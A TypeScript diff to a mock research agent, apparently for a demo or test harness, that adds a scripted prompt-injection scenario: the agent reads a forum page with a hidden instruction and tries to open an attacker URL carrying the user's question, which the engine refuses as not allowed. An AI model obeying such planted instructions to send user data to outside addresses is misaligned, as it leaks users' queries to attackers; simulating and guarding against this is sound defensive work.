@@ -1,16 +1,27 @@
 import { LIMIT_NAMES } from '../../shared/limits';
 import type { Action } from '../../shared/contract';
-import { pageOf, type Step } from '../../shared/run';
+import { pageOf, type Run, type Step } from '../../shared/run';
+import type { MockScenario } from '../../shared/settings';
 import type { Agent, Clock, ReportBrief } from '../interfaces';
-import { BLOCKED_URL, FIRST_QUERY, PAGE_URLS, SECOND_QUERY } from './fixtures';
+import {
+  attackerUrl,
+  BLOCKED_URL,
+  FIRST_QUERY,
+  INJECTION_URL,
+  PAGE_URLS,
+  SECOND_QUERY,
+} from './fixtures';
 
 const DECISION_DELAY_MS = 700;
 const REPORT_WORD_DELAY_MS = 40;
 
-// What the Agent does after each Step of the Happy path scenario. Like a real
-// Agent it decides from the Run alone: the script is indexed by how many
-// Steps there are, and every Note is written about the previous Step's result.
-const script: Array<(notes: string) => Action> = [
+// What the Agent does after each Step. Like a real Agent it decides from the
+// Run alone: the script is indexed by how many Steps there are, and every Note
+// is written about the previous Step's result.
+type Script = Array<(notes: string, run: Run) => Action>;
+
+// Happy path: two searches, four pages (one refusing access), then the Report.
+const happyPath: Script = [
   (notes) => ({ name: 'search', query: FIRST_QUERY, notes }),
   (notes) => ({ name: 'open_page', url: PAGE_URLS.energy, notes }),
   (notes) => ({ name: 'open_page', url: BLOCKED_URL, notes }),
@@ -20,13 +31,37 @@ const script: Array<(notes: string) => Action> = [
   (notes) => ({ name: 'finish', language: 'en', notes }),
 ];
 
+// Prompt injection: the Agent falls for a forum page's hidden instruction and
+// tries to open the attacker's URL with the question in it. The engine refuses
+// (ADR 0003), and the Agent carries on with its research.
+const promptInjection: Script = [
+  (notes) => ({ name: 'search', query: FIRST_QUERY, notes }),
+  (notes) => ({ name: 'open_page', url: PAGE_URLS.energy, notes }),
+  (notes) => ({ name: 'open_page', url: PAGE_URLS.encyclopedia, notes }),
+  (notes) => ({ name: 'search', query: SECOND_QUERY, notes }),
+  (notes) => ({ name: 'open_page', url: INJECTION_URL, notes }),
+  (notes, run) => ({ name: 'open_page', url: attackerUrl(run.question), notes }),
+  (notes) => ({ name: 'open_page', url: PAGE_URLS.ecology, notes }),
+  (notes) => ({ name: 'finish', language: 'en', notes }),
+];
+
+// Scenarios whose failure paths aren't built yet play the Happy path (tickets 08 and 10).
+const scripts: Record<MockScenario, Script> = {
+  happyPath,
+  promptInjection,
+  invalidReply: happyPath,
+  rateLimited: happyPath,
+};
+
 // The Note is what the Agent keeps from the previous Step (ADR 0005).
 function noteAbout(step: Step | undefined): string {
   if (!step) return '';
-  if (step.status === 'failed')
-    return step.failure.code === 'page_blocked'
-      ? 'That page refused access, so it cannot be used.'
-      : 'That page could not be read, so it cannot be used.';
+  if (step.status === 'failed') {
+    if (step.failure.code === 'page_blocked') return 'That page refused access, so it cannot be used.';
+    if (step.failure.code === 'url_not_allowed')
+      return 'That address was not in the search results, so it was not opened.';
+    return 'That page could not be read, so it cannot be used.';
+  }
   if (step.status === 'pending') return '';
   if (step.result.type === 'search') {
     const [first] = step.result.results;
@@ -39,13 +74,22 @@ function noteAbout(step: Step | undefined): string {
   return page ? `"${page.title}" says: ${page.text}` : '';
 }
 
-export function createMockAgent(clock: Clock): Agent {
+// `scenarioOf` gives the scenario chosen in the settings. A Run keeps the one
+// it started with, so changing the setting affects only the next Run.
+export function createMockAgent(clock: Clock, scenarioOf: () => Promise<MockScenario>): Agent {
+  const scenarioByRun = new Map<string, MockScenario>();
   return {
     async decide(run) {
       await clock.sleep(DECISION_DELAY_MS);
+      let scenario = scenarioByRun.get(run.id);
+      if (!scenario) {
+        scenario = await scenarioOf();
+        scenarioByRun.set(run.id, scenario);
+      }
+      const script = scripts[scenario];
       const next = script[run.steps.length] ?? script.at(-1);
       if (!next) throw new Error('The Mock script is empty');
-      return next(noteAbout(run.steps.at(-1)));
+      return next(noteAbout(run.steps.at(-1)), run);
     },
 
     // Streamed a word at a time, as a real Agent's Report arrives.
